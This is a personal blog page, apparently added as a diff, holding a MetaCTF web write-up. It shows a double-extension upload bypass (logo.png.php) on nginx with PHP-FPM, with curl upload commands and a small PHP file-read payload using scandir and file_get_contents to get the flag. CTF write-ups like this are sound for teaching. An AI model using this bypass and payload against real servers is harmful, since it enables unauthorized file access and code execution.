@@ -1,0 +1,70 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>web: brandkit studio - riverxia</title>
+<meta name="description" content="Double extension upload bypass on nginx + PHP-FPM to get arbitrary file read.">
+<link rel="stylesheet" href="/style.css">
+</head><body>
+<div class="top"><div class="logo"><a href="/">riverxia<span>.sh</span></a></div>
+<div class="marq"><span>welcome to riverxia.sh &#9733; CTF player &#9733; competitive programmer &#9733; osu! enjoyer &#9733; rust haver &#9733; thanks for visiting &#9733; welcome to riverxia.sh &#9733; CTF player &#9733; competitive programmer &#9733; osu! enjoyer &#9733; rust haver &#9733; thanks for visiting</span></div></div>
+<div class="frame">
+<aside>
+<div class="box"><h3>~ menu ~</h3><ul class="menu"><li><a class="" href="/">home</a></li><li><a class="on" href="/blog/">blog</a></li><li><a class="" href="/projects/">projects</a></li><li><a class="" href="/uses/">uses</a></li><li><a class="" href="/dots/">dots</a></li><li><a class="" href="/guestbook/">guestbook</a></li></ul></div>
+<div class="box"><h3>email me</h3><p class="mailme"><a href="mailto:river&#64;riverxia.sh">river&#64;riverxia.sh</a></p></div>
+<div class="box"><h3>elsewhere</h3><div class="btns"><a class="b88" style="background:#000;color:#fff" href="https://github.com/TogiFerretFerret">GitHub</a><a class="b88" style="background:#900;color:#fff" href="https://ctftime.org/user/249194">CTFtime</a><a class="b88" style="background:#e4a;color:#fff" href="https://osu.ppy.sh/users/34415790">osu!</a><a class="b88" style="background:#900;color:#fc9" href="https://archiveofourown.org/users/Riverxia">AO3</a></div></div>
+<div class="box mybtn"><h3>link to me</h3><p><picture><source media="(prefers-reduced-motion: reduce)" srcset="/riverxia.png"><img src="/riverxia.gif" width="88" height="31" alt="riverxia.sh"></picture></p>
+<details><summary class="dim">copy the html</summary><textarea readonly rows="5" onfocus="this.select()">&lt;a href=&quot;https://riverxia.sh/&quot;&gt;&lt;img src=&quot;https://riverxia.sh/riverxia.gif&quot; width=&quot;88&quot; height=&quot;31&quot; alt=&quot;riverxia.sh&quot;&gt;&lt;/a&gt;</textarea></details></div>
+<div class="box"><h3>stats</h3><p class="cnt">you are visitor<br><b id="hits">???????</b></p></div>
+</aside>
+<main>
+<p><a href='/blog/'>&lt;&lt; back to blog</a></p><h1>web: brandkit studio</h1><p class='dim'>2026-03-26 <a class='tag' href='/blog/?tag=ctf'>ctf</a> <a class='tag' href='/blog/?tag=web'>web</a> <a class='tag' href='/blog/?tag=writeup'>writeup</a></p><article class='box'><h1>brandkit studio</h1>
+<p>metactf web. branding toolkit — upload a logo, customize colors/text, preview social media assets, download as zip. php behind nginx. upload saves files to <code>/uploads/&lt;session_hash&gt;/&lt;filename&gt;</code> with the original filename. already suspicious.</p>
+<h2>recon</h2>
+<p>upload <code>totally_different_name.jpg</code> → saves as <code>totally_different_name.jpg</code>. filename preserved. interesting.</p>
+<p>try <code>shell.php</code> → blocked. <code>.phtml</code>, <code>.phar</code>, <code>.php5</code>, <code>.pht</code> → blocked. case variations → blocked. blacklist.</p>
+<p>response headers: <code>nginx/1.29.6</code>. php behind php-fpm.</p>
+<h2>double extension bypass</h2>
+<p>blacklist catches <code>.php</code> but not <code>.png.php</code> — double extension, <code>.php</code> at the end:</p>
+<pre class="codehilite"><code class="language-bash">curl -X POST http://target/upload.php \
+  -F &quot;logo=@shell.png.php;filename=logo.png.php;type=image/png&quot;
+</code></pre>
+
+<pre class="codehilite"><code>uploads/eb2147904c0856c967a2d2afa62559b7/logo.png.php
+</code></pre>
+
+<p>uploaded. nginx's <code>location ~ \.php$</code> block matches <code>.php</code> anywhere in the filename and hands it to php-fpm.</p>
+<h2>does it execute?</h2>
+<pre class="codehilite"><code class="language-bash">curl -sv &quot;http://target/uploads/.../logo.png.php?cmd=id&quot;
+&lt; Content-Type: text/html; charset=UTF-8
+</code></pre>
+
+<p><code>text/html</code> not <code>image/png</code> — it's executing. but output is just PNG header bytes, command functions are disabled:</p>
+<pre class="codehilite"><code>disable_functions: exec,passthru,shell_exec,system,proc_open,popen
+</code></pre>
+
+<h2>file read</h2>
+<p><code>file_get_contents()</code> works. prepend PNG magic bytes (<code>\x89PNG\r\n\x1a\n</code>) to pass the image check, upload this:</p>
+<pre class="codehilite"><code class="language-php">&lt;?php
+echo implode(', ', scandir('/'));
+echo file_get_contents('/flag-33ebe70a06a4017da2c4a910cf2aa95f.txt');
+?&gt;
+</code></pre>
+
+<pre class="codehilite"><code class="language-bash">curl &quot;http://target/uploads/.../f.png.php&quot;
+MetaCTF{ju5t_a_b17_0f_f1l3_3x3cut10n_a5_a_tr3at}
+</code></pre>
+
+<p><code>scandir('/')</code> found the randomized flag filename. gg.</p></article><section class='box' id='comments' data-post='7'><noscript>comments need javascript.</noscript></section>
+<footer><hr>this page is best viewed in anything, at any resolution.<br>hand-made, no trackers. js only for the visitor counter and blog comments. &copy; 2026 riverxia &middot; <a href="https://github.com/TogiFerretFerret/Profile-Website">source</a></footer>
+</main>
+</div>
+<script>(function(){var P="riverxia-dev-portfolio",K="AIzaSyC1dC4f5h8_WeOQnvrblH3VJ8pdeU4Iey4",
+D="projects/"+P+"/databases/(default)/documents",U="https://firestore.googleapis.com/v1/",el=document.getElementById("hits");
+function show(n){el.textContent=String(n).padStart(7,"0")}
+function seen(){try{return sessionStorage.getItem("hit")}catch(x){return 1}}
+function mark(){try{sessionStorage.setItem("hit","1")}catch(x){}}
+if(seen()){fetch(U+D+"/counters/visits?key="+K).then(function(r){return r.json()}).then(function(d){show(d.fields.count.integerValue)}).catch(function(){})}
+else{fetch(U+D+":commit?key="+K,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({writes:[{transform:{document:D+"/counters/visits",fieldTransforms:[{fieldPath:"count",increment:{integerValue:"1"}}]}}]})})
+.then(function(r){return r.json()}).then(function(d){show(d.writeResults[0].transformResults[0].integerValue);mark()}).catch(function(){})}})();</script>
+<script type="module" src="comments.js"></script>
+</body></html>
